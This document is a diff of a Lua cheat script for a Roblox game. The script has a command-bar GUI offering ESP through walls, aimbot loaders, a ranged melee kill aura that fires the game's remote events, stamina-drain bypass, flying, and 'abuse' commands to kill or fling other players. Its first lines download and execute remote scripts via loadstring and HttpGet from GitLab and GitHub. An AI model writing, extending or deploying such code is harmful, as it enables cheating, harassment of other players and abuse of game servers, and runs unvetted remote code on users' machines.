 local function doRspy() return pcall(function() loadstring(game:HttpGet("https://gitlab.com/upio/cobalt/-/releases/permalink/latest/downloads/Cobalt.luau"))() end) end
 local function doSimpleSpy() return pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/infyiff/backup/main/SimpleSpyV3/main.lua"))() end) end
-
 local function doJerk()
 return pcall(function()
 local char = M.lp.Character
@@ -3036,9 +2856,7 @@ end
 end)
 end)
 end
-
 local MeleeEvents = { Hit = nil, Swing = nil }
-
 local function findRemoteEventByName(name)
 local found = nil
 local function scan(parent)
@@ -3051,7 +2869,6 @@ end
 scan(M.ReplicatedStorage)
 return found
 end
-
 local function refreshMeleeEvents()
 local ms = M.ReplicatedStorage:FindFirstChild("MeleeStorage")
 if ms then
@@ -3062,11 +2879,9 @@ if not MeleeEvents.Hit then MeleeEvents.Hit = findRemoteEventByName("Hit") end
 if not MeleeEvents.Swing then MeleeEvents.Swing = findRemoteEventByName("Swing") end
 end
 refreshMeleeEvents()
-
 local NPC_PATHS = {{"NPCs","Hostile"},{"ActiveTasks","Location"},{"ActiveTasks","Location","AliveEnemies"},{"ActiveTasks","Folder"},{"WaveSurvival","NPCs"},{"NPCs","Custom"},{"Enemies"},{"Mobs"},{"Zombies"}}
 local NPC_SCAN_COOLDOWN = 1
 local npcCache = { list = {}, lastScan = -math.huge, aimPartCached = nil }
-
 local function collectNpcsRecursive(folder, out)
 for _, child in ipairs(folder:GetChildren()) do
 if child:IsA("Model") then
@@ -3075,7 +2890,6 @@ if h then out[child] = true else collectNpcsRecursive(child, out) end
 elseif child:IsA("Folder") then collectNpcsRecursive(child, out) end
 end
 end
-
 local function findFolders(root, path, index)
 if index > #path then return {root} end
 local found = {}
@@ -3088,7 +2902,6 @@ end
 end
 return found
 end
-
 local function getAuraTargetPart(npc)
 local partName = AuraS.aimPart
 if partName == "Head" then
@@ -3120,7 +2933,6 @@ return nil
 end
 return nil
 end
-
 local function scanNpcs()
 refreshMeleeEvents()
 local found = {}
@@ -3148,20 +2960,17 @@ npcCache.list = list
 npcCache.lastScan = os.clock()
 npcCache.aimPartCached = AuraS.aimPart
 end
-
 local function getCachedNpcs(force)
 local needRescan = force or (os.clock() - npcCache.lastScan >= NPC_SCAN_COOLDOWN) or (npcCache.aimPartCached ~= AuraS.aimPart)
 if needRescan then scanNpcs() end
 return npcCache.list
 end
-
 local function clearNpcEsp()
 for npc, data in pairs(npcEspBoxes) do
 if data.sg and data.sg.Parent then data.sg:Destroy() end
 npcEspBoxes[npc] = nil
 end
 end
-
 local function createNpcEsp(npc)
 if npcEspBoxes[npc] then return end
 local sg = Instance.new("ScreenGui")
@@ -3182,12 +2991,10 @@ local hpBarBg = Instance.new("Frame"); hpBarBg.BackgroundColor3 = Color3.fromRGB
 local hpFill = Instance.new("Frame"); hpFill.BackgroundColor3 = Color3.fromRGB(80, 220, 80); hpFill.BorderSizePixel = 0; hpFill.AnchorPoint = Vector2.new(0,0); hpFill.Position = UDim2.new(0,0,0,0); hpFill.Size = UDim2.new(1,0,1,0); hpFill.ZIndex = 3; hpFill.Parent = hpBarBg
 npcEspBoxes[npc] = {sg=sg, box=box, hpBarBg=hpBarBg, hpFill=hpFill, distText=distText, nameText=nameText, hpText=hpText, npc=npc}
 end
-
--- ===== CAMBIO: NPC ESP solo se muestra si ESP general tambien esta activo =====
 local function updateAllNpcEsp()
 if not S.npcEspEnabled or not S.ESPenabled then
-    if next(npcEspBoxes) ~= nil then clearNpcEsp() end
-    return
+if next(npcEspBoxes) ~= nil then clearNpcEsp() end
+return
 end
 local allNpcs = getCachedNpcs()
 local cam = workspace.CurrentCamera
@@ -3248,19 +3055,16 @@ else data.box.Visible = false; data.hpBarBg.Visible = false end
 end
 end
 end
-
 local function startNpcEspLoop()
 if AuraS.npcEspConn then AuraS.npcEspConn:Disconnect(); AuraS.npcEspConn = nil end
 AuraS.npcEspConn = M.RunService.RenderStepped:Connect(function() updateAllNpcEsp() end)
 end
-
 local function getAuraHitPosition(partPos, playerHeadPos, distance)
 if distance <= AuraS.pullStart then return partPos end
 local pull = math.min(distance - AuraS.pullStart, AuraS.pullMax)
 local dirToMe = (playerHeadPos - partPos).Unit
 return partPos + dirToMe * pull
 end
-
 local function startAura()
 if AuraS.active then return true end
 if not S.abuseMode then return false end
@@ -3300,14 +3104,12 @@ end
 end)
 return true
 end
-
 local function stopAura()
 if not AuraS.active then return end
 AuraS.active = false
 if AuraS.loopConn then AuraS.loopConn:Disconnect(); AuraS.loopConn = nil end
 notifSet("aura", "Aura OFF", false)
 end
-
 local function toggleAura()
 if AuraS.active then
 stopAura()
@@ -3317,9 +3119,7 @@ local ok = startAura()
 if not ok then notifSet("aura", "Aura FAILED", false) end
 end
 end
-
 local function setAuraReach(n) AuraS.reach = math.clamp(tonumber(n) or 21, 1, 30) end
-
 local function setAuraPart(partName)
 local validParts = {"head", "torso", "arms", "legs"}
 local lowerPart = partName:lower()
@@ -3334,7 +3134,6 @@ end
 end
 return false
 end
-
 local function setToggleAuraKey(keyName)
 if T.AuraConn then T.AuraConn:Disconnect(); T.AuraConn = nil end
 if not keyName or keyName == "" then T.AuraKey = nil; return end
@@ -3362,7 +3161,6 @@ end
 end)
 notifTemp("aura_bind", "Aura bind: " .. T.AuraKey:upper(), 1.5)
 end
-
 local function staminaHasMeleeStatus()
 local char = M.lp.Character
 if char and char:FindFirstChild("MeleeStatus", true) then return true end
@@ -3370,7 +3168,6 @@ local bp = M.lp:FindFirstChild("Backpack")
 if bp and bp:FindFirstChild("MeleeStatus", true) then return true end
 return false
 end
-
 local function staminaGetRemote()
 if StaminaS.updateStates and StaminaS.updateStates.Parent then
 return StaminaS.updateStates
@@ -3384,7 +3181,6 @@ return remote
 end
 return nil
 end
-
 local function startStaminaDisable()
 if StaminaS.active then return true end
 local remote = staminaGetRemote()
@@ -3420,7 +3216,6 @@ end)
 notifSet("stamina", "Stamina OFF (no drain)", true)
 return true
 end
-
 local function stopStaminaDisable()
 if not StaminaS.active then return end
 StaminaS.active = false
@@ -3428,11 +3223,9 @@ if StaminaS.conn then StaminaS.conn:Disconnect(); StaminaS.conn = nil end
 StaminaS.sprintState = nil
 notifSet("stamina", "Stamina ON (normal)", false)
 end
-
 local function toggleStaminaDisable()
 if StaminaS.active then stopStaminaDisable() else startStaminaDisable() end
 end
-
 local function setToggleStaminaKey(keyName)
 if T.StaminaConn then T.StaminaConn:Disconnect(); T.StaminaConn = nil end
 if not keyName or keyName == "" then T.StaminaKey = nil; return end
@@ -3449,7 +3242,6 @@ if input.KeyCode == keyCode then toggleStaminaDisable() end
 end)
 notifTemp("stamina_bind", "Stamina bind: " .. T.StaminaKey:upper(), 1.5)
 end
-
 local function makeLine(parent, pos, size)
 local f = Instance.new("Frame")
 f.BackgroundColor3 = C.BORDER
@@ -3459,7 +3251,6 @@ f.Size = size
 f.Parent = parent
 return f
 end
-
 G.gui = Instance.new("Frame")
 G.gui.BackgroundColor3 = C.BG
 G.gui.BorderSizePixel = 0
@@ -3473,7 +3264,6 @@ makeLine(G.gui, UDim2.new(0,0,0,0), UDim2.new(1,0,0,1))
 makeLine(G.gui, UDim2.new(0,0,1,-1), UDim2.new(1,0,0,1))
 makeLine(G.gui, UDim2.new(0,0,0,0), UDim2.new(0,1,1,0))
 makeLine(G.gui, UDim2.new(1,-1,0,0), UDim2.new(0,1,1,0))
-
 G.titleBar = Instance.new("Frame")
 G.titleBar.BackgroundColor3 = C.PANEL
 G.titleBar.BorderSizePixel = 0
@@ -3481,7 +3271,6 @@ G.titleBar.Size = UDim2.new(1,0,0,28)
 G.titleBar.Parent = G.gui
 Instance.new("UICorner", G.titleBar).CornerRadius = UDim.new(0,4)
 makeLine(G.titleBar, UDim2.new(0,0,1,-1), UDim2.new(1,0,0,1))
-
 G.titleLabel = Instance.new("TextLabel")
 G.titleLabel.BackgroundTransparency = 1
 G.titleLabel.Position = UDim2.new(0,10,0,0)
@@ -3492,7 +3281,6 @@ G.titleLabel.Text = HUB_NAME
 G.titleLabel.TextColor3 = C.TEXT
 G.titleLabel.TextXAlignment = Enum.TextXAlignment.Left
 G.titleLabel.Parent = G.titleBar
-
 G.playerCountLabel = Instance.new("TextLabel")
 G.playerCountLabel.BackgroundTransparency = 1
 G.playerCountLabel.Position = UDim2.new(1,-75,0,8)
@@ -3503,7 +3291,6 @@ G.playerCountLabel.Text = #M.Players:GetPlayers() .. " players"
 G.playerCountLabel.TextColor3 = C.SUBTEXT
 G.playerCountLabel.TextXAlignment = Enum.TextXAlignment.Right
 G.playerCountLabel.Parent = G.titleBar
-
 G.pageNavFrame = Instance.new("Frame")
 G.pageNavFrame.BackgroundTransparency = 1
 G.pageNavFrame.Position = UDim2.new(1,-90,0,6)
@@ -3511,7 +3298,6 @@ G.pageNavFrame.Size = UDim2.new(0,60,0,16)
 G.pageNavFrame.Parent = G.titleBar
 G.pageButtons = {}
 G.currentPage = 1
-
 local function createPageBtn(text, page, offsetX)
 local btn = Instance.new("TextButton")
 btn.BackgroundColor3 = C.BTN
@@ -3533,7 +3319,6 @@ end
 createPageBtn("1", 1, 0)
 createPageBtn("2", 2, 21)
 createPageBtn("?", 3, 42)
-
 G.prefixBox = Instance.new("TextButton")
 G.prefixBox.BackgroundColor3 = C.BORDER
 G.prefixBox.BorderSizePixel = 0
@@ -3545,7 +3330,6 @@ G.prefixBox.Text = S.prefix
 G.prefixBox.TextColor3 = C.HINT
 G.prefixBox.Parent = G.titleBar
 Instance.new("UICorner", G.prefixBox).CornerRadius = UDim.new(0,3)
-
 G.prefixHint = Instance.new("TextLabel")
 G.prefixHint.BackgroundColor3 = C.PANEL
 G.prefixHint.BorderSizePixel = 0
@@ -3559,7 +3343,6 @@ G.prefixHint.TextXAlignment = Enum.TextXAlignment.Center
 G.prefixHint.Visible = false
 G.prefixHint.ZIndex = 15
 G.prefixHint.Parent = G.gui
-
 local function setPrefixWaiting(state)
 S.prefixWaiting = state
 if state then
@@ -3575,12 +3358,10 @@ G.prefixBox.Text = S.prefix
 G.prefixHint.Visible = false
 end
 end
-
 G.prefixBox.MouseButton1Click:Connect(function()
 if not S.prefixWaiting then setPrefixWaiting(true)
 else S.prefix = S.defaultPrefix; setPrefixWaiting(false) end
 end)
-
 G.titleBar.InputBegan:Connect(function(i)
 if i.UserInputType == Enum.UserInputType.MouseButton1 then
 if i.Target == G.prefixBox then return end
@@ -3596,7 +3377,6 @@ local d = i.Position - S.dragStart
 G.gui.Position = UDim2.new(S.startPos.X.Scale, S.startPos.X.Offset+d.X, S.startPos.Y.Scale, S.startPos.Y.Offset+d.Y)
 end
 end)
-
 G.hintBar = Instance.new("Frame")
 G.hintBar.BackgroundColor3 = C.PANEL
 G.hintBar.BorderSizePixel = 0
@@ -3616,7 +3396,6 @@ G.hintLabel.TextColor3 = C.HINT
 G.hintLabel.TextXAlignment = Enum.TextXAlignment.Left
 G.hintLabel.TextTruncate = Enum.TextTruncate.AtEnd
 G.hintLabel.Parent = G.hintBar
-
 G.cmdBarFrame = Instance.new("Frame")
 G.cmdBarFrame.BackgroundColor3 = C.PANEL
 G.cmdBarFrame.BorderSizePixel = 0
@@ -3638,7 +3417,6 @@ G.cmdBar.Text = ""
 G.cmdBar.TextXAlignment = Enum.TextXAlignment.Left
 G.cmdBar.ClearTextOnFocus = false
 G.cmdBar.Parent = G.cmdBarFrame
-
 G.acFrame = Instance.new("ScrollingFrame")
 G.acFrame.BackgroundColor3 = C.PANEL
 G.acFrame.BorderSizePixel = 0
@@ -3660,7 +3438,6 @@ G.acPlayers = {}
 G.acSelectedIdx = 0
 G.acCurrentCmd = nil
 G.AC_MAX_ITEMS = 6
-
 local function clearAC()
 for _, item in pairs(G.acItems) do item:Destroy() end
 G.acItems = {}
@@ -3669,14 +3446,12 @@ G.acSelectedIdx = 0
 G.acFrame.Visible = false
 G.acFrame.Size = UDim2.new(1,0,0,0)
 end
-
 local function updateACSelection()
 for i, item in pairs(G.acItems) do
 if i == G.acSelectedIdx then item.BackgroundColor3 = C.ACTIVE; item.TextColor3 = Color3.new(1,1,1)
 else item.BackgroundColor3 = C.BTN; item.TextColor3 = C.TEXT end
 end
 end
-
 local function showAC(cmd, query)
 clearAC()
 G.acCurrentCmd = cmd
@@ -3729,7 +3504,6 @@ G.acSelectedIdx = 1
 updateACSelection()
 G.acFrame.Visible = true
 end
-
 local PLAYER_CMDS = {"view","spectate","esp","unesp","soakill","fling","fling2","goto","copyname","aimbot"}
 local function parseACInput(text)
 local t = text:lower():gsub("^%s+","")
@@ -3741,12 +3515,10 @@ end
 end
 return nil, nil
 end
-
 local function updateHint(hint)
 if hint ~= "" then G.hintLabel.Text = "  " .. hint; G.hintBar.Visible = true
 else G.hintBar.Visible = false end
 end
-
 G.btnSection = Instance.new("Frame")
 G.btnSection.BackgroundTransparency = 1
 G.btnSection.Position = UDim2.new(0,8,0,80)
@@ -3781,7 +3553,6 @@ local btn = G.buttons["fc"]
 if not btn then return end
 btn.Text = T.FCKey and ("Freecam (" .. T.FCKey:upper() .. ")") or "Freecam"
 end
-
 local function setToggleESPKey(keyName)
 if T.ESPConn then T.ESPConn:Disconnect(); T.ESPConn = nil end
 if not keyName or keyName == "" then T.ESPKey = nil; updateESPBtnText() return end
@@ -3801,7 +3572,6 @@ else enableESPAll(); updateBtn("esp", true); notifSet("esp", "ESP ON", true) end
 end
 end)
 end
-
 local function setToggleFCKey(keyName)
 if T.FCConn then T.FCConn:Disconnect(); T.FCConn = nil end
 if not keyName or keyName == "" then T.FCKey = nil; updateFCBtnText() return end
@@ -3821,7 +3591,6 @@ else startFreecam(); updateBtn("fc", S.fcRunning) end
 end
 end)
 end
-
 local function setToggleFlyKey(keyName)
 if T.FlyConn then T.FlyConn:Disconnect(); T.FlyConn = nil end
 if not keyName or keyName == "" then T.FlyKey = nil; return end
@@ -3839,7 +3608,6 @@ if FlyS.flying then stopFly() else local ok = startFly(); if not ok then notifSe
 end
 end)
 end
-
 for _, d in ipairs(btnDefs) do
 local btn = Instance.new("TextButton")
 if d.full then btn.Position = UDim2.new(0,0,0,d.row*ROW_H); btn.Size = UDim2.new(1,0,0,BTN_H)
@@ -3857,7 +3625,6 @@ btn.MouseLeave:Connect(function() if not G.btnActive[d.key] then btn.BackgroundC
 G.buttons[d.key] = btn
 G.btnActive[d.key] = false
 end
-
 G.buttons["esp"].MouseButton1Click:Connect(function()
 if S.ESPenabled then disableESPAll(); updateBtn("esp", false); notifSet("esp", "ESP OFF", false)
 else enableESPAll(); updateBtn("esp", true); notifSet("esp", "ESP ON", true) end
@@ -3876,7 +3643,6 @@ Camera.CameraSubject = M.lp.Character and M.lp.Character:FindFirstChildOfClass("
 updateBtn("fc", false)
 end)
 G.buttons["rejoin"].MouseButton1Click:Connect(function() doRejoin() end)
-
 G.execLabel = Instance.new("TextLabel")
 G.execLabel.BackgroundTransparency = 1
 G.execLabel.Position = UDim2.new(0, 8, 0, 190)
@@ -3902,14 +3668,12 @@ S.execLabelTween:Play()
 S.execLabelTween.Completed:Connect(function() G.execLabel.Visible = false end)
 end)
 end
-
 G.page2Frame = Instance.new("Frame")
 G.page2Frame.BackgroundTransparency = 1
 G.page2Frame.Position = UDim2.new(0,8,0,80)
 G.page2Frame.Size = UDim2.new(1,-16,0,122)
 G.page2Frame.Visible = false
 G.page2Frame.Parent = G.gui
-
 local fcSpeedLabel = Instance.new("TextLabel")
 fcSpeedLabel.BackgroundTransparency = 1
 fcSpeedLabel.Position = UDim2.new(0,0,0,0)
@@ -3939,7 +3703,6 @@ if v and v > 0 then FCInput.SetSpeed(v)
 else fcSpeedBox.Text = "1"; FCInput.SetSpeed(1) end
 scheduleHide()
 end)
-
 local viewLabel = Instance.new("TextLabel")
 viewLabel.BackgroundTransparency = 1
 viewLabel.Position = UDim2.new(0,0,0,24)
@@ -3971,7 +3734,6 @@ G.viewBox.Text = ""
 end
 scheduleHide()
 end)
-
 local unviewBtn = Instance.new("TextButton")
 unviewBtn.BackgroundColor3 = C.BTN
 unviewBtn.BorderSizePixel = 0
@@ -3986,7 +3748,6 @@ Instance.new("UICorner", unviewBtn).CornerRadius = UDim.new(0,3)
 unviewBtn.MouseEnter:Connect(function() unviewBtn.BackgroundColor3 = C.BTNHI end)
 unviewBtn.MouseLeave:Connect(function() unviewBtn.BackgroundColor3 = C.BTN end)
 unviewBtn.MouseButton1Click:Connect(function() stopView() end)
-
 local espTransLabel = Instance.new("TextLabel")
 espTransLabel.BackgroundTransparency = 1
 espTransLabel.Position = UDim2.new(0,0,0,82)
@@ -4005,7 +3766,6 @@ G.espTransBox.Size = UDim2.new(0.45,-4,0,18)
 G.espTransBox.Font = Enum.Font.SourceSans
 G.espTransBox.TextSize = 12
 G.espTransBox.TextColor3 = C.TEXT
--- ===== CAMBIO: valor por defecto refleja espAlpha (0.7) =====
 G.espTransBox.Text = string.format("%.2f", S.espAlpha)
 G.espTransBox.PlaceholderText = "0.01-0.95"
 G.espTransBox.PlaceholderColor3 = C.SUBTEXT
@@ -4021,14 +3781,12 @@ G.espTransBox.Text = string.format("%.2f", v)
 else G.espTransBox.Text = string.format("%.2f", S.espAlpha) end
 scheduleHide()
 end)
-
 G.page3Frame = Instance.new("Frame")
 G.page3Frame.BackgroundTransparency = 1
 G.page3Frame.Position = UDim2.new(0,8,0,80)
 G.page3Frame.Size = UDim2.new(1,-16,0,122)
 G.page3Frame.Visible = false
 G.page3Frame.Parent = G.gui
-
 local infoScroll = Instance.new("ScrollingFrame")
 infoScroll.BackgroundTransparency = 1
 infoScroll.BorderSizePixel = 0
@@ -4041,7 +3799,6 @@ infoScroll.Parent = G.page3Frame
 local infoList = Instance.new("UIListLayout")
 infoList.Padding = UDim.new(0,2)
 infoList.Parent = infoScroll
-
 local COMMAND_INFO = {
 {"esp [player]", "Toggle ESP on player"},
 {"esp all/others/friends/bacons", "ESP groups"},
@@ -4077,7 +3834,6 @@ local COMMAND_INFO = {
 {"untogglenull", "Unbind Null toggle key"},
 {"nullspeed n", "Set Null smoothness (1-2000 | default 600 | max 650 studs/s)"},
 }
-
 local ABUSE_COMMANDS = {
 {"soakill [player]", "Kill player"},
 {"fling [player]", "Fling player"},
@@ -4123,7 +3879,6 @@ local ABUSE_COMMANDS = {
 {"togglestamina [key]", "Bind stamina toggle key"},
 {"untogglestamina", "Unbind stamina toggle key"},
 }
-
 for _, entry in ipairs(COMMAND_INFO) do
 local row = Instance.new("Frame")
 row.BackgroundTransparency = 1
@@ -4151,7 +3906,6 @@ descLabel.TextXAlignment = Enum.TextXAlignment.Left
 descLabel.TextTruncate = Enum.TextTruncate.AtEnd
 descLabel.Parent = row
 end
-
 local abuseInfoRows = {}
 for _, entry in ipairs(ABUSE_COMMANDS) do
 local row = Instance.new("Frame")
@@ -4182,11 +3936,9 @@ descLabel.TextTruncate = Enum.TextTruncate.AtEnd
 descLabel.Parent = row
 table.insert(abuseInfoRows, row)
 end
-
 local function updateAbuseInfoVisibility()
 for _, row in pairs(abuseInfoRows) do row.Visible = S.abuseMode end
 end
-
 local function setAbuseMode(on)
 S.abuseMode = on
 updateAbuseInfoVisibility()
@@ -4209,7 +3961,6 @@ pcall(function() if G.hintBar and G.hintBar.Parent then M.TweenService:Create(G.
 pcall(function() if G.cmdBarFrame and G.cmdBarFrame.Parent then M.TweenService:Create(G.cmdBarFrame, TweenInfo.new(0.8), {BackgroundColor3 = C.PANEL}):Play() end end)
 end
 end
-
 local function switchPage(pageNum)
 if pageNum == G.currentPage then return end
 G.btnSection.Visible = (pageNum == 1)
@@ -4221,12 +3972,10 @@ else btn.BackgroundColor3 = C.BTN; btn.TextColor3 = C.SUBTEXT end
 end
 G.currentPage = pageNum
 end
-
 for pageNum, btn in pairs(G.pageButtons) do
 btn.MouseButton1Click:Connect(function() switchPage(pageNum) end)
 end
 switchPage(1)
-
 local previewHighlight = nil
 local function setPreviewHighlight(plr)
 if previewHighlight and previewHighlight.Parent then previewHighlight:Destroy() end
@@ -4245,7 +3994,6 @@ local function clearPreviewHighlight()
 if previewHighlight and previewHighlight.Parent then previewHighlight:Destroy() end
 previewHighlight = nil
 end
-
 local cmdHints = {
 {p="^esp%s*$", h=function() return S.ESPenabled and "Disable all ESP" or "Enable ESP for everyone" end},
 {p="^toggleesp%s+(%S+)",h=function(m) return "Bind ESP toggle: "..m:upper() end},
@@ -4281,7 +4029,6 @@ local cmdHints = {
 {p="^playercount%s*$",h=function() return S.showPlayerCount and "Disable player count" or "Enable player count" end},
 {p="^pcount%s*$",h=function() return S.showPlayerCount and "Disable player count" or "Enable player count" end},
 {p="^toggleplayercount%s*$",h=function() return S.showPlayerCount and "Disable player count" or "Enable player count" end},
--- ===== CAMBIO: hints para noti =====
 {p="^noti%s*$",h=function() return S.notifVisible and "Notifications already ON" or "Enable notifications" end},
 {p="^notifier%s*$",h=function() return S.notifVisible and "Notifications already ON" or "Enable notifications" end},
 {p="^nonoti%s*$",h=function() return "Disable notifications" end},
@@ -4337,7 +4084,6 @@ local cmdHints = {
 {p="^aimbot%s*$", h=function() if not S.abuseMode then return "Requires abuse mode" end return "Load aimbot script" end},
 {p="^aimbot2%s*$", h=function() if not S.abuseMode then return "Requires abuse mode" end return "Load aimbot 2 script" end},
 }
-
 local function getHint(text)
 local t = text:lower():gsub("^%s+","")
 if t:sub(1, #S.prefix) == S.prefix then t = t:sub(#S.prefix + 1) end
@@ -4348,7 +4094,6 @@ if m ~= nil then return e.h(m) end
 end
 return "Type a command... (press ? for help)"
 end
-
 local function execCmd(raw)
 local str = raw:lower():gsub("^%s+",""):gsub("%s+$","")
 if str == "" then return end
@@ -4525,19 +4270,16 @@ if SafeFlyS.active then stopSafeFly() else local ok = startSafeFly(); if not ok 
 elseif cmd == "unsafefly" or cmd == "nosafefly" then if not S.abuseMode then return end; if SafeFlyS.active then stopSafeFly() end
 elseif cmd == "safeflyspeed" or cmd == "safefs" then if not S.abuseMode then return end; local v = tonumber(arg1); if v and v > 0 then setSafeFlySpeed(v) end
 elseif cmd == "playercount" or cmd == "pcount" or cmd == "toggleplayercount" then
--- ===== CAMBIO: al desactivar manualmente, se limpia playerCountHiddenByESP =====
 S.showPlayerCount = not S.showPlayerCount
 if not S.showPlayerCount then
-    S.playerCountHiddenByESP = false
-    G.playerCountGui.Enabled = false
+S.playerCountHiddenByESP = false
+G.playerCountGui.Enabled = false
 else
-    -- Al activar manualmente, respetar si ESP esta apagado (mostrarlo igual)
-    S.playerCountHiddenByESP = false
-    G.playerCountGui.Enabled = true
+S.playerCountHiddenByESP = false
+G.playerCountGui.Enabled = true
 end
 updatePlayerCountColor()
 showNotify(S.showPlayerCount and "Player Count: ON" or "Player Count: OFF", S.showPlayerCount and C.SUCCESS or C.SUBTEXT)
--- ===== CAMBIO: comandos noti =====
 elseif cmd == "noti" or cmd == "notifier" then
 setNotifVisible(true)
 showNotify("Notifications: ON", C.SUCCESS)
@@ -4548,13 +4290,11 @@ elseif cmd == "ignorenpcs" or cmd == "nonpcs" or cmd == "npcsoff" or cmd == "unn
 elseif cmd == "unignorenpcs" or cmd == "npcs" or cmd == "npcson" then S.npcEspEnabled = true; showNotify("NPC ESP: ON", C.SUCCESS)
 end
 end
-
 G.gui.MouseEnter:Connect(function()
 S.mouseOverGui = true
 if S.hideTimer then task.cancel(S.hideTimer); S.hideTimer = nil end
 end)
 G.gui.MouseLeave:Connect(function() S.mouseOverGui = false; scheduleHide() end)
-
 local function isMouseOverGui()
 if not G.gui.Visible then return false end
 local mousePos = M.UserInputService:GetMouseLocation()
@@ -4566,16 +4306,13 @@ end
 M.UserInputService.InputChanged:Connect(function(input)
 if input.UserInputType == Enum.UserInputType.MouseMovement and G.gui.Visible then S.mouseOverGui = isMouseOverGui() end
 end)
-
 local function isAnyTextboxFocused()
 return G.cmdBar:IsFocused() or fcSpeedBox:IsFocused() or G.viewBox:IsFocused() or G.espTransBox:IsFocused()
 end
-
 local function showGUI()
 if S.hideTimer then task.cancel(S.hideTimer); S.hideTimer = nil end
 G.gui.Visible = true
 end
-
 local function scheduleHide()
 if S.hideTimer then task.cancel(S.hideTimer) end
 S.hideTimer = task.delay(2, function()
@@ -4587,12 +4324,10 @@ clearPreviewHighlight()
 S.hideTimer = nil
 end)
 end
-
 G.cmdBar.Focused:Connect(function() if S.hideTimer then task.cancel(S.hideTimer); S.hideTimer = nil end; showGUI() end)
 fcSpeedBox.Focused:Connect(function() if S.hideTimer then task.cancel(S.hideTimer); S.hideTimer = nil end; showGUI() end)
 G.viewBox.Focused:Connect(function() if S.hideTimer then task.cancel(S.hideTimer); S.hideTimer = nil end; showGUI() end)
 G.espTransBox.Focused:Connect(function() if S.hideTimer then task.cancel(S.hideTimer); S.hideTimer = nil end; showGUI() end)
-
 G.cmdBar.FocusLost:Connect(function(enter)
 if enter and G.cmdBar.Text ~= "" then
 local raw = G.cmdBar.Text
@@ -4609,7 +4344,6 @@ end)
 fcSpeedBox.FocusLost:Connect(function() scheduleHide() end)
 G.viewBox.FocusLost:Connect(function() scheduleHide() end)
 G.espTransBox.FocusLost:Connect(function() scheduleHide() end)
-
 G.cmdBar:GetPropertyChangedSignal("Text"):Connect(function()
 if S.prefixWaiting then return end
 if G.cmdBar.Text:find("\t") then G.cmdBar.Text = G.cmdBar.Text:gsub("\t", "") end
@@ -4621,7 +4355,6 @@ if textForAC:sub(1, #S.prefix) == S.prefix then textForAC = textForAC:sub(#S.pre
 local cmd, query = parseACInput(textForAC)
 if cmd then showAC(cmd, query) else clearAC() end
 end)
-
 M.UserInputService.InputBegan:Connect(function(input, gp)
 if S.prefixWaiting then
 if input.UserInputType ~= Enum.UserInputType.Keyboard then return end
@@ -4667,7 +4400,6 @@ end
 end
 end
 end)
-
 M.Players.PlayerAdded:Connect(function(plr)
 G.playerCountLabel.Text = #M.Players:GetPlayers() .. " players"
 if S.showPlayerCount then updatePlayerCountColor(); showFlash(isFriend(plr)); playPlayerJoinSound() end
@@ -4679,7 +4411,6 @@ if S.ESPenabled then task.wait(0.3); if S.ESPenabled then makeESP(plr) end end
 end)
 end
 end)
-
 M.Players.PlayerRemoving:Connect(function(plr)
 G.playerCountLabel.Text = (#M.Players:GetPlayers() - 1) .. " players"
 if S.showPlayerCount then updatePlayerCountColor() end
@@ -4688,7 +4419,6 @@ soloESPPlayers[plr.Name] = nil
 if playerAddedConns[plr.Name] then playerAddedConns[plr.Name]:Disconnect(); playerAddedConns[plr.Name] = nil end
 if S.viewing == plr then stopView() end
 end)
-
 task.spawn(function()
 while true do
 if G.playerCountLabel and G.playerCountLabel.Parent then G.playerCountLabel.Text = #M.Players:GetPlayers() .. " players" end
@@ -4696,21 +4426,18 @@ if S.showPlayerCount then updatePlayerCountColor() end
 task.wait(1)
 end
 end)
-
 local function onCharacterDied()
 if FlyS.flying then stopFly() end
 if SafeFlyS.active then stopSafeFly() end
 if AuraS.active then stopAura() end
 if S.walkflingActive then stopWalkfling() end
 end
-
 local function setupDeathListener()
 local char = M.lp.Character
 if not char then return end
 local hum = char:FindFirstChildOfClass("Humanoid")
 if hum then hum.Died:Connect(onCharacterDied) end
 end
-
 M.lp.CharacterAdded:Connect(function(char)
 task.wait(0.5)
 setupDeathListener()
@@ -4718,7 +4445,6 @@ if WS.active then task.wait(0.1); wsApply() end
 end)
 setupDeathListener()
 startNpcEspLoop()
-
 if _G.CmdConfigs then
 task.spawn(function()
 task.wait(1)
@@ -4728,6 +4454,5 @@ task.wait(0.1)
 end
 end)
 end
-
 end
 __RUN__()
